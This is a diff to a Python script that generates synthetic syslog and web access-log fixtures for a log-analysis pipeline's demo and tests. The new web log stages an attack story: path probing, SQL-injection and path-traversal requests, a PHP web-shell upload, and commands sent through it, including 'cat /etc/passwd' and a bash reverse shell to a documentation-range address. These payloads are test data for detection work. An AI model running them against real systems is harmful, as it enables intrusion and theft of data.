@@ -1,9 +1,9 @@
 #!/usr/bin/env python3
-"""generate the synthetic syslog dataset used by `cargo run -- demo` and the dataset tests.
+"""generate the synthetic logs used by `cargo run -- demo` and the dataset tests.
 
-every line follows "mon dd hh:mm:ss host process[pid]: message", the format both rust
-parsers accept. each os folder mixes quiet background noise with one attack story so the
-pipeline has something real to find. output is deterministic (fixed seed).
+linux, macos and windows are syslog lines, web is the access log of an online shop. each folder mixes quiet
+background noise with one attack story so the pipeline has something real to find. output is deterministic
+(fixed seed), and all addresses come from the ranges reserved for documentation.
 
 usage: python scripts/generate_testdata.py
 """
@@ -13,6 +13,7 @@ from __future__ import annotations
 import random
 from datetime import datetime, timedelta
 from pathlib import Path
+from urllib.parse import quote_plus
 
 ROOT = Path(__file__).resolve().parent.parent / "testdata"
 rng = random.Random(1337)
@@ -139,9 +140,118 @@ def windows() -> None:
     sys_.write(ROOT / "windows" / "system.log")
 
 
+# an online shop. a stranger looks for pages that do not exist, tries the usual attacks, finds an upload that
+# takes scripts as well as pictures, and sends commands to the script
+INTRUDER = "203.0.113.50"
+SCRIPT = "/uploads/avatars/me.php"
+# minutes after ten, and what was typed into the script
+TYPED = [
+    (17, "id"),
+    (18, "uname -a"),
+    (19, "cat /etc/passwd"),
+    (21, "ls -la /var/www/html"),
+    (24, f"bash -c 'bash -i >& /dev/tcp/{INTRUDER}/4444 0>&1'"),
+]
+
+
+def at(hour: int, minute: int, second: int = 0) -> datetime:
+    return datetime(2026, 12, 1, hour, minute, second)
+
+
+class AccessLog:
+    """the combined format of apache, on a server that lives an hour ahead of utc"""
+
+    def __init__(self) -> None:
+        self.entries: list[tuple[datetime, str]] = []
+
+    def add(self, t: datetime, ip: str, request: str, status: int, size: int | str, agent: str, user: str = "-") -> None:
+        local = t + timedelta(hours=1)
+        line = f'{ip} - {user} [{local:%d/%b/%Y:%H:%M:%S} +0100] "{request}" {status} {size} "-" "{agent}"'
+        self.entries.append((t, line))
+
+    def write(self, path: Path) -> None:
+        path.parent.mkdir(parents=True, exist_ok=True)
+        # requests that arrive in the same second stay in the order they were made
+        lines = [line for _, line in sorted(self.entries, key=lambda e: e[0])]
+        path.write_text("\n".join(lines) + "\n", encoding="ascii", newline="\n")
+
+
+def shop_visits(log: AccessLog, rng: random.Random) -> None:
+    # apache writes quotes inside a field as \", and what is not ascii as \x..
+    agents = [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0",
+        "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.1 Safari/605.1.15",
+        'Mozilla/5.0 (Linux; Android 14; \\"Fold\\" 5) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Mobile Safari/537.36',
+    ]
+    pages = [
+        ("/", 8240),
+        ("/shoes", 15410),
+        ("/shoes/trail-7", 9830),
+        ("/caf%C3%A9-cups", 7715),
+        ("/search?q=blue+shoes", 6120),
+        ("/search?q=rock+%26+roll%20shirt", 5930),
+        ("/cart", 4310),
+    ]
+    visitors = [f"192.0.2.{n}" for n in (17, 34, 58, 91, 133)] + ["2001:db8:4f2::1d", "2001:db8:a1:7::c0de"]
+    for _ in range(34):
+        ip, agent = rng.choice(visitors), rng.choice(agents)
+        t = at(6, 0) + timedelta(seconds=rng.randint(0, 8 * 3600))
+        for page, size in rng.sample(pages, rng.randint(2, 5)):
+            log.add(t, ip, f"GET {page} HTTP/1.1", 200, size + rng.randint(-40, 40), agent)
+            log.add(t, ip, "GET /assets/shop.css HTTP/1.1", rng.choice([200, 304]), 18211, agent)
+            t += timedelta(seconds=rng.randint(8, 95))
+        if rng.random() < 0.3:
+            log.add(t, ip, "POST /cart HTTP/1.1", 302, 0, agent)
+        if rng.random() < 0.3:
+            log.add(t, ip, "GET /favicon.ico HTTP/1.1", 404, 196, agent)
+    for minute in range(0, 8 * 60, 10):
+        log.add(at(6, 0) + timedelta(minutes=minute), "192.0.2.10", "GET /health HTTP/1.1", 200, 2, "uptime-check/2.1")
+    for minute in (12, 14, 19):
+        log.add(at(8, minute), "192.0.2.20", "GET /backoffice/orders HTTP/1.1", 200, 22107, agents[0], "maria")
+    # what reaches every server on the internet: a connection that says nothing, and one that speaks tls to the wrong port
+    log.add(at(7, 41, 3), "198.51.100.200", "-", 408, "-", "-")
+    log.add(at(7, 41, 9), "198.51.100.200", "\\x16\\x03\\x01\\x05\\xa8\\x01", 400, 484, "-")
+
+
+def web() -> None:
+    # numbers of its own, so that a change here leaves the other logs as they are
+    rng = random.Random(1201)
+    log = AccessLog()
+    shop_visits(log, rng)
+    # a stranger who tries one thing and goes
+    for target in ("/index.php?id=1'%20AND%201=1--", "/index.php?id=1%27%20UNION%20SELECT%20user,password%20FROM%20users--"):
+        log.add(at(7, 41, 20), "198.51.100.200", f"GET {target} HTTP/1.1", 404, 196, "Mozilla/5.0")
+
+    agent = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+    t = at(10, 2)
+    for name in (
+        "admin", "administrator", "backup", "backup.zip", "config.php", "console", "db.sql", "debug", "dev", "dump.sql",
+        "info.php", "install", "login.php", "manager/html", "old", "phpinfo.php", "phpmyadmin/", "private", "server-status",
+        "setup.php", "shell.php", "staging", "test", "test.php", "tmp", "upload.php", "vendor/", "wp-admin/", "wp-login.php",
+        ".env", ".git/config",
+    ):
+        t += timedelta(seconds=rng.randint(0, 2))
+        log.add(t, INTRUDER, f"GET /{name} HTTP/1.1", 403 if name == "server-status" else 404, 196, agent)
+    for minute, target in (
+        (9, "/shoes?color=1%27%20OR%20%271%27=%271"),
+        (10, "/shoes?color=1%27%20AND%20SLEEP(5)--%20-"),
+        (11, "/download?file=../../../../../../etc/passwd"),
+        (12, "/download?file=%252e%252e/%252e%252e/%252e%252e/etc/passwd"),
+    ):
+        log.add(at(10, minute, rng.randint(0, 59)), INTRUDER, f"GET {target} HTTP/1.1", 403, 199, agent)
+    log.add(at(10, 14, 5), INTRUDER, "GET /account/avatar HTTP/1.1", 200, 3120, agent)
+    log.add(at(10, 16, 31), INTRUDER, "POST /account/avatar HTTP/1.1", 302, 0, agent)
+    log.add(at(10, 16, 44), INTRUDER, f"GET {SCRIPT} HTTP/1.1", 200, 0, agent)
+    for minute, command in TYPED:
+        target = f"{SCRIPT}?cmd={quote_plus(command)}"
+        log.add(at(10, minute, 12), INTRUDER, f"GET {target} HTTP/1.1", 200, 40 + rng.randint(10, 900), agent)
+    log.write(ROOT / "web" / "access.log")
+
+
 if __name__ == "__main__":
     linux()
     macos()
     windows()
+    web()
     total = sum(len(p.read_text().splitlines()) for p in ROOT.rglob("*") if p.is_file())
     print(f"wrote {total} lines into {ROOT}")
